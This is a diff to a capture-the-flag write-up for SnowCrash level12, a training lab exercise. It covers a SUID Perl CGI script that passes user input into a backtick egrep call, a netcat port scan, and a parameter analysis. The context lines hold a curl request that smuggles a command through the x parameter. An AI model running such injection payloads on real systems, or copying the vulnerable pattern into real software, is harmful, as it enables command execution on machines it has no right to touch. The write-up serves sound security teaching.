@@ -5,3 +5,89 @@ there is a service from apache running on port 80
 `curl 'http://10.12.248.115:4646/level12.pl?x=$(/*/SCRIPT.SH)'`
 
 `getflag > /tmp/file`
+
+# Abstract
+
+***
+
+# Steps
+## Initital indications
+
+```shell
+level12@SnowCrash:~$ ls -l
+total 4
+-rwsr-sr-x+ 1 flag12 level12 464 Mar  5  2016 level12.pl
+```
+
+```shell
+level12@SnowCrash:~$ find / -user flag12 -print 2>/dev/null
+/var/www/level12
+/var/www/level12/level12.pl
+/rofs/var/www/level12
+/rofs/var/www/level12/level12.pl
+```
+When running ls we can find a file called level12.pl with SUID bit and owner flag12. .pl is the file extension for [Perl scripts](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#phpperllua-scripting). Opening the file shows the following code:
+
+```shell
+#!/usr/bin/env perl
+# localhost:4646
+use CGI qw{param};
+print "Content-type: text/html\n\n";
+
+sub t {
+  $nn = $_[1];
+  $xx = $_[0];
+  $xx =~ tr/a-z/A-Z/;
+  $xx =~ s/\s.*//;
+  @output = `egrep "^$xx" /tmp/xd 2>&1`;
+  foreach $line (@output) {
+      ($f, $s) = split(/:/, $line);
+      if($s =~ $nn) {
+          return 1;
+      }
+  }
+  return 0;
+}
+
+sub n {
+  if($_[0] == 1) {
+      print("..");
+  } else {
+      print(".");
+  }
+}
+
+n(t(param("x"), param("y")));
+```
+
+When executing it with `./level12.pl`, we can see the following in the terminal:
+```shell
+Content-type: text/html
+
+..level12@SnowCrash:~$
+```
+
+The two dots `..`indicate that the script was already fully executed. 
+
+If we summarize the information gained so far (Perl script, flag12 ownership of var/www folders, script with html and port mention and suid bit with owner flag12), it seems reasonable to assume that we are dealing with a web-based vulnerability here that we can exploit. Also *port 4646* is mentioned in the script. We should check, if it is open.
+
+## Further indications
+
+Port scanning with [netcat](https://github.com/hennneh/snow-crash/wiki/Commands-and-Tools#netcat) leads to following information:
+
+```level12@SnowCrash:~$ nc -z -v 192.168.178.45 1-10000 2>&1 | grep "succeeded"
+Connection to 192.168.178.45 80 port [tcp/http] succeeded!
+Connection to 192.168.178.45 4242 port [tcp/*] succeeded!
+Connection to 192.168.178.45 4646 port [tcp/*] succeeded!
+Connection to 192.168.178.45 4747 port [tcp/*] succeeded!
+```
+As expected *port 4646* is open.
+This means that we should be able to reach our script via port 4646. Let's have a look on what can be done with the script and find the vulnerability.
+
+## Script analysis
+
+The line with `use CGI qw{param};` allows us to use parameters with perl CGI (Common Gateway Interface). Arguments can be passed with `?ARGUMENT=XXX` in the URL as query parameters. [[xxx]](https://www.cs.ait.ac.th/~on/O/oreilly/perl/learn32/ch18_04.htm), [[yxx]](https://en.wikipedia.org/wiki/URL)
+
+Let us now analyze if and how the parameter are used in the script. `n(t(param("x"), param("y")));` uses the CGI param() function previously loaded, so that our arguments need to be called `x` and `y` in the URL to be assigned correctly.
+
+With that the subroutine `t` is called whose return is the argument for subroutine `n`. [[xxx]](https://perldoc.perl.org/perlsub), [[ccc]](https://perldoc.perl.org/functions/sub)
